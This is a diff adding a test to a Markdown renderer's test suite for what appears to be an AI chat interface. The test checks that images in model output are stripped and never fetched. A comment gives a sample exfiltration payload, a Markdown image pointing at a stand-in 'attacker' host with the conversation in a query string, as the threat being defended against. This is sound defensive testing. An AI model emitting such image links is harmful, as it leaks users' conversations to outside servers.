@@ -57,6 +57,22 @@ describe("Markdown", () => {
     expect(link).toHaveAttribute("rel", expect.stringContaining("noopener"));
   });
 
+  // Phase 8 (D2): an image in the model's Markdown would make the browser fetch an outside URL,
+  // which can leak the conversation (e.g. ![](https://attacker/?q=…)). It must never render.
+  it("imagem em Markdown não vira <img> nem busca a URL; o link ao lado mantém rel seguro", async () => {
+    const { container } = await renderStory(S.NaoEncontrado, meta, {
+      text: "Antes ![x](https://a/b.png) depois. Veja [o site](https://a/c) e [![y](https://a/d.png)](https://a/e).",
+    });
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("https://a/b.png");
+    expect(container.innerHTML).not.toContain("https://a/d.png");
+    expect(container).toHaveTextContent("Antes depois. Veja o site e .");
+    const link = screen.getByRole("link", { name: "o site" });
+    expect(link).toHaveAttribute("href", "https://a/c");
+    expect(link).toHaveAttribute("rel", "noopener noreferrer");
+    expect(link).toHaveAttribute("target", "_blank");
+  });
+
   it("texto simples sem citação continua igual", async () => {
     await renderStory(S.NaoEncontrado, meta);
     expect(screen.getByText("Não encontrei isso no manual.")).toBeInTheDocument();
